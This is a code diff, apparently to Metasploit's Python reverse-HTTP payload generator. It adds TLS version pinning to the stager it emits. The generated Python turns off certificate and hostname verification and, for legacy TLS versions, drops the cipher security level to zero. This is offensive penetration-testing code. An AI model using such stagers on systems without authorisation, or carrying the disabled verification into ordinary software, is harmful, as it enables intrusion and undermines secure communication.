@@ -33,7 +33,8 @@ module Payload::Python::ReverseHttp
       user_agent:     ds['HttpUserAgent'],
       header_host:    ds['HttpHostHeader'],
       header_cookie:  ds['HttpCookie'],
-      header_referer: ds['HttpReferer']
+      header_referer: ds['HttpReferer'],
+      ssl_version:    ds['SSLVersion']
     })
     opts[:scheme] = 'http' if opts[:scheme].nil?
 
@@ -104,10 +105,36 @@ module Payload::Python::ReverseHttp
       # Context added to HTTPSHandler in 2.7.9 and 3.4.3
       cmd << "if (vi[0]==2 and vi>=(2,7,9)) or vi>=(3,4,3):\n"
       cmd << "\timport ssl\n"
-      cmd << "\tsc=ssl.SSLContext(ssl.PROTOCOL_SSLv23)\n"
+      python_version = Msf::Payload::Python::SSL_VERSIONS[opts[:ssl_version].to_s.upcase]
+      legacy = %w[TLSv1 TLSv1_1].include?(python_version)
+      if python_version
+        cmd << "\tif hasattr(ssl,'TLSVersion'):\n"
+        cmd << "\t\tsc=ssl.SSLContext(getattr(ssl,'PROTOCOL_TLS_CLIENT',getattr(ssl,'PROTOCOL_TLS',ssl.PROTOCOL_SSLv23)))\n"
+        cmd << "\t\tsc.minimum_version=getattr(ssl.TLSVersion,'#{python_version}')\n"
+        cmd << "\t\tsc.maximum_version=getattr(ssl.TLSVersion,'#{python_version}')\n"
+        if legacy
+          cmd << "\t\ttry:sc.set_ciphers('DEFAULT:@SECLEVEL=0')\n"
+          cmd << "\t\texcept ssl.SSLError:pass\n"
+        end
+        cmd << "\telif hasattr(ssl,'PROTOCOL_#{python_version}'):\n"
+        cmd << "\t\tsc=ssl.SSLContext(ssl.PROTOCOL_#{python_version})\n"
+        if legacy
+          cmd << "\t\ttry:sc.set_ciphers('DEFAULT:@SECLEVEL=0')\n"
+          cmd << "\t\texcept ssl.SSLError:pass\n"
+        end
+        cmd << "\telse:\n"
+        cmd << "\t\tsys.stderr.write(\"SSLVersion pin unavailable on this Python/OpenSSL build; using default TLS\\n\")\n"
+        cmd << "\t\tsc=ssl.SSLContext(ssl.PROTOCOL_SSLv23)\n"
+      else
+        cmd << "\tsc=ssl.SSLContext(ssl.PROTOCOL_SSLv23)\n"
+      end
       cmd << "\tsc.check_hostname=False\n"
       cmd << "\tsc.verify_mode=ssl.CERT_NONE\n"
       cmd << "\ths.append(ul.HTTPSHandler(0,sc))\n"
+      if python_version
+        cmd << "else:\n"
+        cmd << "\tsys.stderr.write(\"SSLVersion pin requires Python 2.7.9+ or 3.4.3+; using default TLS\\n\")\n"
+      end
     end
 
     if proxy_host.to_s != ''
